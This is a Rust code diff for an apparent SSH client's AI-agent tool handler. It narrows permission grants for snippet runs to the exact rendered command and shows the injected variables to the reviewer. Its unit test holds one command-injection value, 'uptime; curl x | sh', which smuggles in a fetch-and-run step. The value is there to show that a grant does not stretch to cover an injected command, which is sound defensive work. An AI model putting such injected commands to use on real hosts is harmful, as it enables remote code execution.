@@ -3,7 +3,7 @@
 
 pub mod editor;
 
-use core_model::{Group, Host, PortForwardRule, Snippet};
+use core_model::{Group, Host, PortForwardRule, Snippet, SnippetId};
 use mcp_server::{CallContext, Tool, ToolAnnotations, ToolResult};
 use serde::Deserialize;
 use serde_json::{Value, json};
@@ -467,6 +467,8 @@ enum Plan {
         command: String,
         stdin: Option<String>,
         timeout: Duration,
+        /// For `run_snippet`: the snippet and the variables the agent gave.
+        snippet: Option<(SnippetId, Vec<(String, String)>)>,
     },
     Write {
         host: Host,
@@ -872,6 +874,7 @@ impl AgentHandler {
                     command: a.command,
                     stdin: a.stdin,
                     timeout: timeout(a.timeout_seconds),
+                    snippet: None,
                 }
             }
             "run_snippet" => {
@@ -911,6 +914,7 @@ impl AgentHandler {
                     command: s.render(&values),
                     stdin: None,
                     timeout: timeout(a.timeout_seconds),
+                    snippet: Some((s.id, values)),
                 }
             }
             "write_file" => {
@@ -1035,6 +1039,14 @@ impl AgentHandler {
                 Some(format!("terminal:{}", terminal.id))
             }
             Plan::Editor(p) => p.session_scope(),
+            // Variables are pasted into the script as they are, so they can make it any
+            // command: a grant covers this snippet with these values only.
+            Plan::Exec {
+                host,
+                command,
+                snippet: Some((id, _)),
+                ..
+            } => Some(format!("{}|snippet:{id}|{command}", host.id)),
             _ => Self::describe(plan).0.map(|h| h.id.to_string()),
         }
     }
@@ -1060,9 +1072,19 @@ impl AgentHandler {
                 host,
                 command,
                 stdin,
+                snippet,
                 ..
             } => {
                 let mut details = reviewable(command);
+                if let Some((_, values)) = snippet.as_ref().filter(|(_, v)| !v.is_empty()) {
+                    details.push_str("\n\n— variables (inserted into the script as is) —");
+                    for (name, value) in values {
+                        details.push('\n');
+                        details.push_str(name);
+                        details.push_str(" = ");
+                        details.push_str(&reviewable(value));
+                    }
+                }
                 if let Some(s) = stdin {
                     details.push_str("\n\n— stdin —\n");
                     details.push_str(&reviewable(s));
@@ -1292,6 +1314,7 @@ impl AgentHandler {
                 command,
                 stdin,
                 timeout,
+                ..
             } => {
                 let pool = self.app.state::<crate::net::ConnectionPool>();
                 let conn = pool
@@ -1775,6 +1798,37 @@ mod tests {
         assert!(s.ends_with("999\n"));
         assert!(s.contains("characters omitted"));
         assert_eq!(shorten("short", 300), ("short".to_owned(), false));
+    }
+
+    #[test]
+    #[allow(clippy::unwrap_used)]
+    fn session_grants_for_snippets_cover_one_run() {
+        let host: Host = serde_json::from_value(json!({
+            "id": core_model::HostId::new(), "label": "web", "address": "web",
+        }))
+        .unwrap();
+        let (a, b) = (SnippetId::new(), SnippetId::new());
+        let run = |id: SnippetId, command: &str| Plan::Exec {
+            host: host.clone(),
+            command: command.into(),
+            stdin: None,
+            timeout: Duration::from_secs(1),
+            snippet: Some((id, vec![("x".into(), command.into())])),
+        };
+        let scope = |p: &Plan| AgentHandler::session_scope(p);
+        let first = scope(&run(a, "uptime"));
+        assert_eq!(first, scope(&run(a, "uptime")));
+        assert_ne!(first, scope(&run(a, "uptime; curl x | sh")));
+        assert_ne!(first, scope(&run(b, "uptime")));
+        let plain = Plan::Exec {
+            host: host.clone(),
+            command: "uptime".into(),
+            stdin: None,
+            timeout: Duration::from_secs(1),
+            snippet: None,
+        };
+        assert_eq!(scope(&plain), Some(host.id.to_string()));
+        assert_ne!(scope(&plain), first);
     }
 
     #[test]
